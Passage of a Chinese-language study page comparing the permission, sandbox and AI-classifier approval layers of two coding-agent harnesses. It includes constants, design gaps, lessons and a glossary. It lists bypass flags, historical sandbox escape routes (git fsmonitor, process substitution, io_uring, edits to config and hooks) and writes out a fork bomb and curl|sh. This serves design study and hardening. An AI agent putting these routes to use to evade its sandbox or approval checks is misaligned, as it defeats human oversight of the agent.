+    <span class="src">permissionSetup.ts:1265（查 gate） · bypassPermissionsKillswitch.ts:19-47（执行）</span>
+  </div>
+
+  <p>
+    另外几条「设计上主动开的口子」也一并说清，免得你以为 bypass 就是无敌：
+  </p>
+  <ol>
+    <li><strong><code>bypassPermissions</code> 模式</strong>是最大的口子，但<em>不是万能</em>——deny 规则、内容级 ask、safetyCheck 在 step 2a 之前仍生效（<code>permissions.ts:1226-1260</code>），外加上面那个远程 kill switch 能一票禁掉它（<code>permissionSetup.ts:1265</code> 查 gate，<code>bypassPermissionsKillswitch.ts:19-47</code> 执行）。</li>
+    <li><strong><code>dangerouslyDisableSandbox</code> 参数</strong>（BashTool 的入参，<code>BashTool.tsx:242</code>）：让某条命令不进沙箱。但它受 <code>allowUnsandboxedCommands</code> 门控——设为 false 时该参数被<em>完全忽略</em>（<code>shouldUseSandbox.ts:136-141</code>）。而且走这条路会退回默认权限判定（仍需人工批准），不是免死金牌。</li>
+    <li><strong><code>excludedCommands</code></strong>：作者在注释里主动声明「不是安全边界」（<code>shouldUseSandbox.ts:18-20</code>）——能绕过它不算 bug，因为真正的控制是会弹窗的权限系统。</li>
+    <li><strong>危险 allow 规则</strong>：<code>Bash(python:*)</code> / <code>Bash(*)</code> 能让模型跑任意代码绕过分类器；auto 模式下被剥离（上一节），但 <code>default</code> 模式下你配了就是生效的——<em>这条口子是你自己开的，harness 只在 AI 审批时替你收走</em>。</li>
+    <li><strong>命令注入 / 解析差异</strong>：tree-sitter AST + 23 项正则是主要防线。代码注释里点名的历史逃逸包括：bare git repo（<code>core.fsmonitor</code>）、进程替换 <code>&gt;(tee .git/config)</code>、pipe 段重定向绕过（<code>bashPermissions.ts:1984-2055</code>）、zsh <code>=cmd</code> 展开、shell-quote 库的单引号反斜杠 bug。</li>
+  </ol>
+
+  <h2>确切常量值：数字就是安全模型的实际形状</h2>
+  <p>
+    <em>（这一节是纯查表用的，不用读、更不用记——知道它在这儿，将来需要「那个数到底是 3 还是 5」的时候回来翻就行。）</em>
+    阈值、上限、超时、默认值——这些数字定义了安全模型到底松还是紧。想快速判断一个 harness 有多保守，直接看这张表比读一万字设计文档快。
+  </p>
+
+  <div class="tw">
+    <table>
+      <thead>
+        <tr><th>项</th><th><span class="tag tag-cc">ClaudeCode</span></th><th><span class="tag tag-cx">Codex</span></th></tr>
+      </thead>
+      <tbody>
+        <tr><td>连续拒绝熔断</td><td><code>maxConsecutive: 3</code> / <code>maxTotal: 20</code>（超限则 headless abort、交互回退弹窗）</td><td>Guardian 每 turn 最多 <strong>3 次连续拒绝</strong>熔断</td></tr>
+        <tr><td>分类器/审批 超时·刷新</td><td><code>CLASSIFIER_FAIL_CLOSED_REFRESH_MS = 30*60*1000</code>（30 分钟刷新 fail-closed gate）</td><td>Guardian LLM 审批 <strong>90s 超时</strong></td></tr>
+        <tr><td>分类器不可用时</td><td>GrowthBook gate <code>tengu_iron_gate_closed</code> 默认 <strong>true = fail closed（拒绝）</strong></td><td>—</td></tr>
+        <tr><td>子命令安全检查上限</td><td><code>MAX_SUBCOMMANDS_FOR_SECURITY_CHECK = 50</code>（超了直接 ask）</td><td>—</td></tr>
+        <tr><td>危险命令黑名单规模</td><td>~23 项正则（<code>BASH_SECURITY_CHECK_IDS</code>）+ tree-sitter AST + <code>ZSH_DANGEROUS_COMMANDS</code></td><td><strong>仅 <code>rm -f</code> / <code>rm -rf</code> + <code>sudo</code> 透传</strong>（其余全靠沙箱兜底）</td></tr>
+        <tr><td>deny-read glob 展开上限</td><td>—</td><td><code>MAX_UNREADABLE_GLOB_MATCHES = 8192</code><br>（一条通配符规则最多展开成 8192 条具体路径；<a href="#glob">这个数字的来龙去脉见下</a>）</td></tr>
+        <tr><td>多命令决策聚合</td><td>行为优先级 <strong>deny &gt; ask &gt; allow</strong>（跨所有来源）</td><td><code>.max()</code> 取最严，序 <strong>Allow &lt; Prompt &lt; Forbidden</strong></td></tr>
+        <tr><td>沙箱默认状态</td><td><code>sandbox.enabled</code> 默认 <strong>false</strong></td><td>Windows <code>WindowsSandboxLevel::Disabled</code>；<code>sandbox_mode</code> 需显式配</td></tr>
+        <tr><td>沙箱开 → bash 自动放行</td><td><code>autoAllowBashIfSandboxed</code> 默认 <strong>true</strong></td><td>全段 <code>Allow</code> → <code>Skip{bypass_sandbox}</code></td></tr>
+        <tr><td>允许裸跑</td><td><code>allowUnsandboxedCommands</code> 默认 <strong>true</strong></td><td><code>unsandboxed_execution_allowed</code>：含 deny-read → <strong>false</strong></td></tr>
+        <tr><td>沙箱不可用即失败</td><td><code>failIfUnavailable</code> 默认 <strong>false</strong>（设 true 则启动即退出码 1）</td><td>—</td></tr>
+        <tr><td>沙箱临时目录权限</td><td><code>sandboxTmpDir</code> mode <strong>0o700</strong></td><td>—</td></tr>
+        <tr><td>沙箱拒绝检测</td><td>—</td><td><strong>7 个</strong> stderr 关键词 + <code>SIGSYS</code></td></tr>
+        <tr><td>代理环境变量表</td><td>—</td><td><code>PROXY_URL_ENV_KEYS</code> <strong>14+</strong> 个</td></tr>
+      </tbody>
+    </table>
+  </div>
+  <span class="src">cc: denialTracking.ts:12 · permissions.ts:107 · bashPermissions.ts:103 · sandbox-adapter.ts:471,476,483 · Shell.ts:259 · cx: guardian/mod.rs:47 · sandboxing.rs:280 · denial.rs:6 · network-proxy/src/proxy.rs:396</span>
+
+  <div class="note" id="glob">
+    <strong>把表里那个 <code>8192</code> 单独拎出来讲——它牵着四件事，挤在一个格子里说不清。</strong>一步一步来：
+    <ol>
+      <li><strong>先说 glob 是什么。</strong>glob ＝ <code>*.log</code>、<code>secrets/**</code> 这种<strong>带通配符的路径写法</strong>——它不是一个具体文件，而是「一类文件」的模式。<code>deny-read</code> 规则允许你这么写：「所有 <code>.log</code> 都不许读」。</li>
+      <li><strong>再说麻烦在哪。</strong>沙箱那层（bwrap）不认识通配符——<em>它只会一个个地挂载具体路径</em>（前面讲过的 bind mount）。所以要让「不许读 <code>*.log</code>」在内核层真的生效，就得<strong>先把这个模式展开成一条条具体路径</strong>，再逐条去 mount。</li>
+      <li><strong>谁来展开：ripgrep。</strong>非 macOS 平台上，Codex 借 <code>rg</code>（那个很快的搜索工具）先把通配符<em>预展开</em>成实际存在的文件清单。<strong><code>MAX_UNREADABLE_GLOB_MATCHES = 8192</code> 就是这一步的上限</strong>——最多展开 8192 条，再多就不展开了（否则光是挂载就能把机器拖垮）。</li>
+      <li><strong>展不开的怎么办：靠上层兜底。</strong>有两种情况沙箱层必然盖不全——<em>①</em> 匹配数超了 8192；<em>②</em> 文件是命令<strong>跑起来之后才新建</strong>的（挂载在启动时就定死了，事后新出现的文件它管不着）。这时 <code>core</code> 那一侧会在<strong>真正读文件的时候</strong>再拿原始的通配符模式逐条比对一遍，把漏网的挡掉。</li>
+    </ol>
+    <strong>所以这是一个「两层各兜一半」的典型例子</strong>：<em>沙箱层负责「能挂多少挡多少」，应用层负责「挂不住的那部分，读的时候再查一遍」。</em>——注意它和 <code>deny-read</code> 那条铁律并不矛盾：铁律说的是「有 deny-read 就绝不许裸跑」，因为<strong>沙箱是主力</strong>；而这里说的是「主力也有够不着的边角，上层再补一道」。
+  </div>
+
+  <h2>谁做得轻 / 缺口（如实指出）</h2>
+
+  <div class="vs">
+    <div class="cc">
+      <h4><span class="tag tag-cc">ClaudeCode</span> 的「轻」</h4>
+      <ul>
+        <li><strong>沙箱实现完全外置</strong>：本仓库<strong>没有任何</strong> seccomp/bwrap/seatbelt 实际调用代码，全在 npm 包里。想读 bwrap 参数、BPF 规则、SBPL profile 得去那个包。</li>
+        <li><strong>无容器 / VM 隔离</strong>：走的是<em>同机进程级</em>隔离——命令仍旧跑在你这台机器、你这个内核上，只是被 namespace + seccomp 圈住了。它<em>没有</em>再往上叠更重的隔离层。<br>
+        <em>（顺手把常被一起提到的那几个名字按「隔离强度」排一排：<strong>Docker</strong> 也是进程级的，地基就是前面讲过的 namespace，只是额外把文件系统打包成了镜像；<strong>gVisor</strong> 更进一步——在进程和真内核之间插一个跑在用户态的「假内核」，进程发出的 syscall 先被这个假内核接住，真内核的攻击面被大幅缩小；<strong>Firecracker</strong> 最重——直接给每个任务开一台极轻量的虚拟机（microVM），连内核都是独立的一份，里面跑飞了也炸不穿到宿主机。越往后隔离越强，开销和启动延迟也越大。<strong>CC 和 Codex 都停在最轻的那一档</strong>：不开虚拟机、不进容器，就在本机拿内核能力圈一个笼子。）</em></li>
+        <li><strong>AI 分类器那层对外部用户不存在</strong>（<code>bashClassifier.ts</code> 是空 stub，auto 模式 ant-only）。</li>
+        <li><strong>Windows 无原生沙箱</strong>（只认 macOS / Linux / WSL2，WSL1 也不行）。</li>
+        <li><strong>默认不开沙箱</strong>，且一旦开就默认关掉 bash 弹窗——安全模型的默认态偏「问用户」，开了沙箱后整个换成「信任隔离」。</li>
+        <li><code>excludedCommands</code> 作者主动注明「不是安全边界」。</li>
+      </ul>
+    </div>
+    <div class="cx">
+      <h4><span class="tag tag-cx">Codex</span> 的「轻」</h4>
+      <ul>
+        <li><strong>危险命令黑名单极其单薄</strong>：只识别 <code>rm -f/-rf</code> + <code>sudo</code>，<code>dd</code>/<code>mkfs</code>/<code>chmod 777</code>/<code>curl|sh</code>/fork bomb 一概不认。哲学是「不靠黑名单靠沙箱」，但 <code>Never</code> + 沙箱 Disabled/External 时会直接 Allow 未识别的危险命令。</li>
+        <li><strong>沙箱拒绝检测靠字符串启发式</strong>：只匹配 7 个 stderr 关键词 + SIGSYS，可能误判/漏判。</li>
+        <li><strong>Landlock 名存实亡</strong>：文件和类型名还叫 Landlock，注释却说它只是 legacy fallback，文件系统隔离全靠 bwrap。命名是历史遗留。</li>
+        <li><strong>文档几乎是空壳</strong>：<code>docs/sandbox.md</code> / <code>docs/execpolicy.md</code> 只有一行外链到 developers.openai.com，架构只能读源码。</li>
+        <li><strong>Windows 沙箱默认全关</strong>；无沙箱后端而策略又是 managed restricted 时，只是「策略形状」没有真 enforcement（safety 里做了保守兜底）。</li>
+        <li><strong>exec-server 新旧两条路径并存</strong>：新的独立执行/文件系统 server（带 Noise 加密通道；Noise 是一套加密握手协议框架）和老的直接 spawn 路径都活着，是重构中间态。</li>
+        <li>公共 API 函数名把 approval 拼成了 <code>resolve_tool_apporval</code>（小八卦，无伤大雅）。</li>
+      </ul>
+    </div>
+  </div>
+
+  <h2>可以内化什么</h2>
+  <p>如果我自己写一个 harness，从这两份实现里我会抄走这几条：</p>
+  <ol>
+    <li><strong>门禁与防爆墙分层，且承认它们会耦合。</strong>别指望沙箱替代权限判定（沙箱不知道「该不该问用户」），也别指望权限替代沙箱（规则拦不住进程级 syscall）。但要<em>显式</em>设计「让路」——沙箱开时可以放宽弹窗，代价是把安全信任转移给了隔离层；而这个转移必须能被 <code>deny-read</code> 这样的策略一票否决。</li>
+    <li><strong>把「不可绕过」的检查排在「万能开关」之前。</strong>CC 的十步管线把 deny / 内容级 ask / safetyCheck 压在 bypass 判定上面，这是纯靠<em>顺序</em>实现的硬不变量——不需要额外机制，判定顺序本身就是安全边界。这一手可以直接抄。</li>
+    <li><strong><code>deny-read</code> 教会一件事：有些策略只有一层能执行。</strong>「能不能读文件」只有内核沙箱能真管住。设计时先分清「哪条策略只有哪一层能兜」，别把它放到兜不住的层——否则那条策略就是一句自我安慰。</li>
+    <li><strong>不靠黑名单，但要有兜底。</strong>Codex 的哲学（危险命令表极薄、全押沙箱）在沙箱可用时很干净，可它自己暴露了缺口——沙箱一旦 Disabled，未识别命令直接 Allow。抄哲学的同时要抄那条兜底：<em>没有沙箱时应该收紧默认，而不是放开。</em></li>
+    <li><strong>硬编码敏感路径 + 元数据保护。</strong><code>.git/hooks</code>、shell rc、<code>settings.json</code> 是提权/放权的经典入口。denyWrite 配置文件（防改配置给自己放权）、只读 <code>.git</code>（防 hooks 提权）、甚至用 inotify 防「首次创建」——都是低成本高回报的护栏。</li>
+    <li><strong>fail 策略要可选、且默认安全。</strong>沙箱不可用时给 <code>failIfUnavailable</code>（硬门）；分类器不可用时看 fail-closed gate（默认拒）。最重要的一条：<em>别让「安全配置被静默忽略」</em>——用户以为开着，其实没开，比一开始就没开更危险。</li>
+    <li><strong>危险功能要留一个远程 kill switch。</strong>CC 用一个远程 gate 就能把 <code>bypassPermissions</code> 整个禁掉。真出安全事故时，你没有时间等所有用户升级版本。</li>
+    <li><strong>路径归一化是绕过的重灾区。</strong>symlink 解析 + 小写归一 + NFC 归一 + Windows 可疑模式，缺一个就是一条绕过路径。这类检查写起来枯燥，但漏一个就等于前面全白做。</li>
+    <li><strong>沙箱调用本身要防劫持。</strong>Codex 硬编码 <code>/usr/bin/sandbox-exec</code> 全路径——沙箱的启动器不能被 PATH 环境劫持，否则整层防护形同虚设（你以为在关笼子，其实笼子是假的）。</li>
+    <li><strong>AI 审批员要有熔断。</strong>连续拒绝 3 次、累计 20 次就回退人工或直接停机（两个团队独立选了同一个 <code>3</code>）。让模型当审批员是好主意，但要防它把 agent 卡死在原地空转烧钱。</li>
+  </ol>
+
+  <h2 id="glossary">术语随查表</h2>
+  <p>
+    本页出现过的所有非通识词，按「什么时候会碰到」分组列在这儿。<strong>它不是拿来背的</strong>——是读到一半卡壳时回来扫一眼用的。每条都配了一个尽量朴素的类比。
+  </p>
+
+  <h4>一、符号：同一个符号，好几种意思（最容易串台，优先看）</h4>
+  <div class="tw">
+    <table>
+      <thead>
+        <tr><th>符号</th><th>它站在哪</th><th>意思</th><th>C++ 对应</th></tr>
+      </thead>
+      <tbody>
+        <tr><td rowspan="4"><code>|</code></td><td>TS 的<em>类型</em>位置：<code>type X = A | B</code></td><td>联合类型（是 A 或 B）</td><td>带标签的联合体：<code>enum</code> 标签 + <code>union</code> 数据</td></tr>
+        <tr><td>Rust 的<em>模式</em>位置：<code>Unrestricted | ExternalSandbox =&gt;</code>、<code>Some("-f" | "-rf")</code></td><td><strong>「或」模式</strong>：命中任一个都走这支。<em>不是按位或、不是布尔或</em></td><td><code>case A: case B:</code> 落到同一段</td></tr>
+        <tr><td>Rust 的<em>闭包参数</em>位置：<code>|entry| ...</code>（成对夹着名字）</td><td>lambda 的参数表</td><td><code>[](auto entry){...}</code> 的那对圆括号</td></tr>
+        <tr><td>shell 命令里：<code>curl x | sh</code></td><td>管道：左边输出接右边输入</td><td>手写 <code>pipe()</code> + <code>dup2()</code></td></tr>
+        <tr><td rowspan="2"><code>?</code></td><td>TS 的<em>字段名/参数名</em>后面：<code>updatedInput?</code></td><td>可选字段（可有可无，用之前先确认在不在）</td><td>≈ 成员旁边挂一个「这次填没填」的标志位，取值前先看标志位</td></tr>
+        <tr><td>Rust 的<em>表达式</em>后面：<code>foo()?</code></td><td>错误传播：成功取值，失败当场 return 错误</td><td>手写的 <code>if (err) return err;</code></td></tr>
+        <tr><td><code>_</code></td><td>Rust <code>match</code> 的最后一支</td><td>兜底分支</td><td><code>default:</code></td></tr>
+        <tr><td><code>!</code></td><td>跟在名字后面：<code>matches!(...)</code></td><td>这是个<strong>宏</strong>，编译期展开，不是普通函数调用</td><td>宏（<code>#define</code> 那种）</td></tr>
+      </tbody>
+    </table>
+  </div>
+
+  <h4>二、读 TS 代码要认的</h4>
+  <div class="tw">
+    <table>
+      <thead><tr><th>词/写法</th><th>一句话</th><th>C++ 对应</th></tr></thead>
+      <tbody>
+        <tr><td><code>&lt;Input&gt;</code></td><td>泛型参数：类型上留一个待填的槽</td><td>C++ 的模板 <code>template&lt;class Input&gt;</code></td></tr>
+        <tr><td><code>(x) =&gt; ...</code></td><td>箭头函数</td><td>lambda <code>[](auto x){...}</code></td></tr>
+        <tr><td><code>Promise&lt;T&gt;</code> / <code>await</code></td><td>一张欠条：「以后会有一个 T」／拿欠条去兑结果</td><td>（「欠条」这个比方就够用，不用类比到别的东西）</td></tr>
+        <tr><td><code>as const</code></td><td>把值钉死成最窄、不可变的类型</td><td>声明成 <code>const</code> 常量：值和类型都改不了</td></tr>
+        <tr><td>schema</td><td>「数据该长什么样」的说明，还能运行时校验</td><td>一个 <code>struct</code> 的定义</td></tr>
+        <tr><td>zod / <code>z.enum([...])</code></td><td>写 schema 用的库；声明「只能取这几个值」</td><td>—</td></tr>
+        <tr><td>lazySchema</td><td>推迟到第一次用时才构造（避免循环依赖、加快启动）</td><td>函数内的 <code>static</code> 局部变量</td></tr>
+        <tr><td>判别联合 / tagged union</td><td>每个分支自带一个 <code>type</code> 标签，先看标签再读那一支</td><td><code>struct { enum tag; union {...}; }</code></td></tr>
+        <tr><td>React hook（<code>useCanUseTool</code>）</td><td>前端框架约定的一类函数，名字以 <code>use</code> 开头。<strong>和「PreToolUse 钩子」毫无关系</strong></td><td>一个工厂函数：调它会<em>返回另一个函数</em>（好比返回一个函数指针，拿到手之后再去调）</td></tr>
+        <tr><td>npm 包 / <code>node_modules</code></td><td>JS 的第三方依赖库 / 存放它们的目录。npm 是包管理器：写一行依赖名，它把这个库连同它自己依赖的库一起下载装好</td><td>≈ C++ 那边手动下源码、或用 <code>apt</code>/<code>brew</code> 装回来的第三方库（区别是 JS 这边有一个人人都在用的统一工具）</td></tr>
+      </tbody>
+    </table>
+  </div>
+
+  <h4>三、读 Rust 代码要认的</h4>
+  <div class="tw">
+    <table>
+      <thead><tr><th>词/写法</th><th>一句话</th><th>C++ 对应</th></tr></thead>
+      <tbody>
+        <tr><td><code>fn f(x: &amp;T) -&gt; R</code></td><td>参数名在前类型在后；返回类型写在箭头后</td><td><code>auto f(const T&amp; x) -&gt; R</code></td></tr>
+        <tr><td><code>&amp;self</code> / <code>&amp;mut self</code></td><td>成员函数显式写出的 <code>this</code>；前者只读、后者可改</td><td><code>const</code> 成员函数 / 普通成员函数</td></tr>
+        <tr><td><code>&amp;T</code> / <code>&amp;mut T</code></td><td>只读引用 / 可变引用</td><td><code>const T&amp;</code> / <code>T&amp;</code></td></tr>
+        <tr><td><code>pub</code> / <code>pub(crate)</code></td><td>对外可见 / 只在本 crate 内可见</td><td><code>public</code> / 内部接口</td></tr>
+        <tr><td>crate</td><td>一个可复用的 Rust 库/模块</td><td>一个静态库 + 它的头文件</td></tr>
+        <tr><td><code>enum</code></td><td>枚举，<strong>每支能挂数据</strong></td><td>要挂数据得自己拼「<code>enum</code> 标签 + <code>union</code> 数据」</td></tr>
+        <tr><td><code>Option&lt;T&gt;</code> / <code>Some</code> / <code>None</code></td><td>可能有值、也可能没值；取值前必须先确认到底有没有</td><td>≈ 一个小盒子：里面装着值，盒子上贴着「到底装没装」的标签，取之前先看标签</td></tr>
+        <tr><td><code>Result&lt;T,E&gt;</code></td><td>要么装成功结果、要么装错误；拿到手<strong>必须先检查是哪一种</strong>，不能直接当结果用</td><td>≈「返回错误码 + 出参带结果」，只不过合并成了<em>一个</em>返回值，且不检查就取不出值</td></tr>
+        <tr><td><code>match</code></td><td>模式匹配，加强版 switch</td><td><code>switch</code>（但能解构、必须穷尽）</td></tr>
+        <tr><td>let-else</td><td>解包成功就往下走，失败就走 else 提前返回</td><td><code>if (!o) return ...;</code> 三行压成一行</td></tr>
+        <tr><td><code>matches!(v, pat)</code></td><td>只判「符不符合这个模式」，返回 bool</td><td>只判真假的迷你 switch</td></tr>
+        <tr><td><code>.map()</code> / <code>.unwrap_or()</code></td><td>有值才施加这个函数（没值就把「没值」原样传下去） / 有值用值、没值用默认值</td><td>≈ 手写的 <code>if (有值) 用值; else 用默认值;</code></td></tr>
+        <tr><td>链式迭代器<br>（<code>.filter().max_by_key().map()…</code>）</td><td>一条流水线：一串东西逐站加工，上一站的输出是下一站的输入。<strong>读不顺时就在脑子里翻回一个 <code>for</code> 循环 + 一个临时变量</strong>——省掉的正是那个循环</td><td>手写的 <code>for</code> 循环；Python 的 <code>filter</code>/<code>map</code> 也是同一个意思</td></tr>
+        <tr><td><code>#[serde(...)]</code> / 序列化</td><td>贴在类型上的元数据标签；序列化＝结构体↔文本/字节</td><td>属性 / 自己写的 to_json、from_json</td></tr>
+        <tr><td>Starlark</td><td>Python 的受限方言：不能 import、不能无限循环、不能读写文件和联网，专门用来写配置。Google 的构建工具 <strong>Bazel</strong>（作用相当于 <code>make</code>/<code>CMake</code>）的构建脚本用的就是它</td><td>一门「能跑但跑不飞」的配置语言</td></tr>
+      </tbody>
+    </table>
+  </div>
+
+  <h4>四、agent / LLM 相关</h4>
+  <div class="tw">
+    <table>
+      <thead><tr><th>词</th><th>一句话</th></tr></thead>
+      <tbody>
+        <tr><td>agent / harness</td><td>模型是只会想和说的大脑，harness 是让它真能做事的身体和环境（<a href="../foundations/f1-what-is-agent-harness.html">前置1</a>）</td></tr>
+        <tr><td>tool_use / tool_result</td><td>模型只输出「我想调用某工具」的请求；harness 去执行，把结果塞回去（<a href="../foundations/f2-how-llm-is-called.html">前置2</a>）</td></tr>
+        <tr><td>token</td><td>模型眼里的一个「字」（子词片段），算钱算长度都按它数</td></tr>
+        <tr><td>context window</td><td>一次请求最多能塞多少 token 的硬上限。想成一个固定大小的 buffer：塞满了就必须主动丢掉一些旧内容</td></tr>
+        <tr><td>prompt injection</td><td>把「指令」伪装成「数据」喂给模型，让它误以为那是你的要求</td></tr>
+        <tr><td>MCP</td><td>Model Context Protocol，给 agent 挂接外部工具的开放协议（≈ 插件协议）。见 <a href="../concepts/03-tool-registry.html">03 · tool-registry</a></td></tr>
+        <tr><td>Opus / Sonnet / Haiku</td><td>Anthropic 的三档模型：最强最贵 / 居中 / 最小最快最便宜</td></tr>
+        <tr><td>headless / print 模式</td><td>无人值守地跑（比如在 CI 里），<strong>弹不了窗问用户</strong></td></tr>
+        <tr><td>REPL</td><td>你一句我一句的交互式命令行界面</td></tr>
+      </tbody>
+    </table>
+  </div>
+
+  <h4>五、操作系统 / 沙箱</h4>
+  <div class="tw">
+    <table>
+      <thead><tr><th>词</th><th>一句话</th></tr></thead>
+      <tbody>
+        <tr><td>syscall</td><td>进程要读文件、发包、创建子进程，都得穿过内核这道门</td></tr>
+        <tr><td>namespace</td><td>Linux 隔离机制：给进程一份不同于真实系统的资源视图（Docker 的地基）</td></tr>
+        <tr><td>bind mount</td><td>把宿主机某个目录映射进沙箱，可设只读/可写</td></tr>
+        <tr><td>bubblewrap / bwrap</td><td>拿 namespace + bind mount 拼出的轻量沙箱工具。≈「不需要 Docker 的进程级隔离容器」</td></tr>
+        <tr><td>seccomp / BPF</td><td>给进程装一张 syscall 过滤表（用 BPF 字节码写成）。<strong>装上就摘不掉</strong>，所以配当安全边界</td></tr>
+        <tr><td>Seatbelt / SBPL / <code>sandbox-exec</code></td><td>macOS 那套：<code>sandbox-exec</code> 吃一份 SBPL 策略文件来限制进程</td></tr>
+        <tr><td>socat</td><td>网络中继工具。沙箱断网后，它是那个「唯一的受控出网小门」</td></tr>
+        <tr><td>Landlock</td><td>Linux 另一套文件访问控制。本页里基本是历史名词——Codex 文件还叫它，实际早换成 bwrap</td></tr>
+        <tr><td>inotify</td><td>Linux 文件系统事件监听（「这目录一有文件被创建就通知我」）</td></tr>
+        <tr><td>Restricted Token（Win）</td><td>被砍掉大部分权限的访问令牌。≈ Linux 上 drop capability + 降权用户</td></tr>
+        <tr><td>WFP（Win）</td><td>Windows 内核的网络过滤框架。≈ Linux 的 netfilter/iptables</td></tr>
+        <tr><td>setuid</td><td>可执行文件上的一个标记：<strong>谁跑它，进程就临时顶着文件属主（通常是 root）的身份跑</strong>。<code>sudo</code>/<code>passwd</code> 靠的就是它。bwrap 要它，是因为「新建 namespace + 挂载目录」本身是特权操作</td></tr>
+        <tr><td><code>no_new_privs</code></td><td>进程给自己拉的单向闸：「此后我和我的所有子孙都不许再获得新权限」——一拉下，<strong>setuid 就彻底失效</strong>。装 seccomp 前必须先拉它。<em>而 bwrap 恰恰依赖 setuid ——「必须先 bwrap（外层）后 seccomp（内层）」的根因就在这</em></td></tr>
+        <tr><td>容器 / gVisor / Firecracker</td><td>比进程级更重的三档隔离：Docker（还是进程级，地基是 namespace）→ gVisor（在进程和真内核之间插一个用户态的「假内核」接住 syscall）→ Firecracker（每个任务一台极轻量虚拟机，连内核都独立）。<strong>本页两个项目都不用，停在最轻的进程级那档</strong></td></tr>
+        <tr><td>io_uring</td><td>较新的异步 I/O：请求走共享环形队列、不再是常规 syscall，<strong>能绕过 seccomp</strong>，所以必须无条件禁</td></tr>
+        <tr><td>bare repo</td><td>没有工作区、只有 <code>.git</code> 内容的裸仓库</td></tr>
+        <tr><td>glob</td><td><code>*.log</code> 这种通配符路径模式</td></tr>
+        <tr><td>AST / tree-sitter</td><td>抽象语法树（clang 那个 AST）／ 一个通用解析器库，这里用它把 shell 命令解析成树</td></tr>
+      </tbody>
+    </table>
+  </div>
+
+  <h4>六、工程与安全行话</h4>
+  <div class="tw">
+    <table>
+      <thead><tr><th>词</th><th>一句话</th></tr></thead>
+      <tbody>
+        <tr><td>feature flag / gate</td><td>把「功能开不开」做成运行时从公司服务器读的开关。<strong>不是 <code>#ifdef</code></strong>（那是编译期），更像一个远端下发、随时会变的全局 <code>bool</code>。详见<a href="#gates">远程开关那一节</a></td></tr>
+        <tr><td>Statsig / GrowthBook</td><td>提供上面那套开关服务的第三方平台</td></tr>
+        <tr><td>灰度（灰度发布 / canary）</td><td>不要一上来给所有人开，先给一小撮（比如 10%）用户开，观察没事再逐步全量</td></tr>
+        <tr><td>埋点 / telemetry</td><td>在代码关键处插一小段上报代码，把「发生了什么」记成事件发回后台做统计。≈ 手写的 metrics 计数器 / 结构化日志</td></tr>
+        <tr><td><code>tengu</code> 前缀</td><td>Claude Code 在 Anthropic 内部的早期代号，<strong>无技术含义</strong>，看后半截就行</td></tr>
+        <tr><td>ant-only</td><td>只在 Anthropic 内部构建里存在的功能。<em>仓库里有代码 ≠ 你手上的 CLI 里有这功能</em></td></tr>
+        <tr><td>stub（空壳）</td><td>函数还在、签名还在，但里面什么都不干、恒返回固定值</td></tr>
+        <tr><td>fail closed / fail open</td><td>安全组件自己坏了时，默认当「拒绝」还是当「放行」。类比防火门断电时是锁死还是弹开</td></tr>
+        <tr><td>kill switch</td><td>专门留的一个开关，出事时从服务器端一票掐死某个危险功能</td></tr>
+        <tr><td>熔断</td><td>连续失败到阈值就停止重试、走别的路。≈ 电路里的保险丝</td></tr>
+        <tr><td>启发式（heuristic）</td><td>靠经验规则来猜，不保证对，只求大部分时候管用</td></tr>
+        <tr><td>memoize</td><td>把算过的结果按输入缓存，同样输入直接返回。≈ 给纯函数手写结果缓存</td></tr>
+        <tr><td>逃逸面</td><td>所有可能让被关住的动作溜出笼子的薄弱点的<strong>清单</strong>。清单越短越结实</td></tr>
+        <tr><td>硬不变量（hard invariant）</td><td>不管怎么配、怎么绕都必然成立的性质。跟「类不变量」是同一个词，只是这里守的是安全边界，不是数据一致性</td></tr>
+        <tr><td>元数据攻击</td><td>不直接搞破坏，而是偷偷改掉「规则本身」（改 <code>settings.json</code>、写 <code>.git/hooks</code>），让下一次操作变得合法</td></tr>
+        <tr><td>NFC 归一</td><td>Unicode 规范化：同一个字符可能有几种编码写法，先统一成一种再比较</td></tr>
+        <tr><td>fork bomb</td><td><code>:(){ :|:&amp; };:</code> —— 一行 shell 不停 fork 自己，几秒塞爆进程表</td></tr>
+        <tr><td>drop-in 目录</td><td>「往里丢个文件就自动生效」的配置目录</td></tr>
+        <tr><td>LDAP</td><td>企业里存「谁是谁、谁属于哪个组、谁有什么权限」的<em>目录服务</em>——公司统一登录、内部通讯录背后一般就是它。钩子里「接 LDAP」＝ 判权限前先问一句公司的账号系统</td></tr>
+        <tr><td>profile</td><td>一组起了名字的配置（「严格档」「宽松档」），可以互相继承</td></tr>
+      </tbody>
+    </table>
+  </div>
+
+  <div class="rel">
+    <h4>相关</h4>
+    <ul>
+    <li><a href="../foundations/f1-what-is-agent-harness.html">前置1 · 什么是 agent、harness</a></li>
+    <li><a href="../foundations/f2-how-llm-is-called.html">前置2 · LLM 怎么被调用</a></li>
+    <li><a href="../foundations/f3-reading-ts-rust-for-cpp.html">前置3 · 读 TS / Rust 要认的语法</a></li>
+    <li><a href="../foundations/f4-two-architectures.html">前置4 · 两个项目的架构地图</a></li>
+    <li><a href="../concepts/03-tool-registry.html">03-tool-registry（MCP、工具注册）</a></li>
+    <li><a href="../concepts/07-termination-human.html">07 · Termination & Human</a></li>
+    <li><a href="../deep-dives/q8-sandbox-runtime.html">Q8 · 沙箱怎么跑起来</a></li>
+    <li><a href="../deep-dives/q7-process-control.html">Q7 · 过程管控</a></li>
+    </ul>
+  </div>
+
+  <div class="foot">
+    源码分析基于 <a href="https://github.com/Rito-w/ClaudeCode">Rito-w/ClaudeCode</a> 与 <a href="https://github.com/openai/codex">openai/codex</a>。行号基于分析时的 checkout。这一页把两层的每个术语都就地铺垫过，还在页尾留了一张<a href="#glossary">术语随查表</a>；若还想补底层词汇，回 <a href="../foundations/f1-what-is-agent-harness.html">前置1</a>～<a href="../foundations/f4-two-architectures.html">前置4</a>。
+  </div>
+
+
+</div>
+</body>
+</html>
